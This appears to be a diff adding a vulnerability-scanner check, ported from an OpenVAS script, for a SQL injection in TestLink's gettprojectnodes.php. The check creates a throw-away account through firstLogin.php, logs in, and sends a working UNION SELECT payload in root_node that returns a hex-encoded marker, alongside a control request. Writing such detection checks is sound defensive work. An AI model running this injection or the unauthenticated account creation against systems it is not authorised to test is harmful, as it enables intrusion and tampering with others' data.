@@ -1,0 +1,144 @@
+# TestLink gettprojectnodes.php root_node SQL injection (Aug 2012, no CVE)
+#
+# lib/ajax/gettprojectnodes.php concatenates the root_node parameter into a SELECT, so an authenticated
+# session can append a UNION SELECT and read any value. TestLink builds without admin let the first visitor
+# create a user through firstLogin.php, which is how the check obtains a session.
+#
+# Detection (QoD 97, exploitation proof): create a throw-away account with random credentials through
+# firstLogin.php, log in with it, then GET lib/ajax/gettprojectnodes.php?root_node=-1 union select
+# 0x53514c2d496e6a656374696f6e2d54657374,2,3,4,5,6-- with the session cookie. The hex literal is the text
+# "SQL-Injection-Test": it can only come back decoded if the database ran the injected UNION. Control: the
+# same request with root_node=-1 must not contain the marker. Only the marker is recorded. Directories tried:
+# site root, /testlink.
+#
+# Ported from OpenVAS/Greenbone NASL 2012/gb_testlink_54990.nasl (GPL-2.0-only);
+# improvement: a control request.
+uid: 6c7e0b52-3a1d-4b8e-9f24-5d8a1c3b7e60
+name: "TestLink gettprojectnodes.php root_node SQL injection"
+description: |
+  TestLink does not sanitise the root_node parameter of lib/ajax/gettprojectnodes.php before using it in an SQL
+  query, so any logged-in user can run a UNION SELECT.
+
+  This check creates a throw-away user through firstLogin.php, logs in, and requests the page with a UNION
+  SELECT that returns the hex-encoded text "SQL-Injection-Test". A finding is reported when that text, which is
+  absent from the request, appears in the answer and does not appear for a harmless root_node. The check writes
+  one user record to the target.
+cves: []
+cvss: 7.0
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [testlink, sqli, union, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - https://www.securityfocus.com/bid/54990
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      let l = "u" + rand_str(8);
+      let p = "P" + rand_str(10);
+      let fnm = "n" + rand_str(6);
+      let ln = "m" + rand_str(6);
+      let body = "login=" + l + "&password=" + p + "&password2=" + p + "&firstName=" + fnm + "&lastName=" + ln + "&email=" + ln + "%40example.org&doEditUser=Add+User+Data";
+      let lbody = "reqURI=&destination=&tl_login=" + l + "&tl_password=" + p + "&login_submit=Login";
+      #{ body: body, blen: strlen(body), lbody: lbody, llen: strlen(lbody) }
+
+  - id: init-acct
+    action: set_var
+    var_name: acct
+    var_value: {banner: null}
+    loop:
+      over: ["", "/testlink"]
+      var: tl_dir
+
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {banner: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: null}
+
+  - id: create
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{tl_dir}}/firstLogin.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{rnd.blen}}\r\n\r\n{{rnd.body}}"
+    timeout_secs: 10
+    store_as: acct
+
+  - id: do-login
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{tl_dir}}/login.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{rnd.llen}}\r\n\r\n{{rnd.lbody}}"
+    condition: 'type_of(acct.banner) == "string" && ereg("^HTTP/1\\.[01] 200", acct.banner) && stridx(acct.banner, "location.href=") >= 0'
+    timeout_secs: 10
+    store_as: login
+
+  - id: session
+    action: script
+    store_as: sess
+    code: |
+      let b = if type_of(login.banner) == "string" { login.banner } else { "" };
+      let ok = ereg("^HTTP/1\\.[01] 200", b) && stridx(b, "location.href=") >= 0;
+      let m = eregmatch("Set-Cookie: ([^;]*);", b);
+      #{ cookie: if ok && m.len() > 1 { m[1] } else { "" } }
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{tl_dir}}/lib/ajax/gettprojectnodes.php?root_node=-1"
+    headers:
+      Cookie: "{{sess.cookie}}"
+    condition: 'strlen(sess.cookie) > 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{tl_dir}}/lib/ajax/gettprojectnodes.php?root_node=-1+union+select+0x53514c2d496e6a656374696f6e2d54657374,2,3,4,5,6--"
+    headers:
+      Cookie: "{{sess.cookie}}"
+    condition: 'ctl.status > 0 && type_of(ctl.body) == "string" && stridx(ctl.body, "SQL-Injection-Test") < 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: check
+    action: script
+    store_as: res
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: inj.status > 0 && stridx(b, "SQL-Injection-Test") >= 0 }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "TestLink gettprojectnodes.php SQL injection"
+        description: "A UNION SELECT appended to root_node of lib/ajax/gettprojectnodes.php returned its hex-encoded marker text, which the control request did not: the parameter is used in SQL without sanitising."
+        remediation: "Update TestLink to a release that fixes the root_node handling, and close firstLogin.php once the first administrator exists."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{tl_dir}}/lib/ajax/gettprojectnodes.php with a UNION SELECT root_node returned the marker SQL-Injection-Test; root_node=-1 did not"
+      stop: true
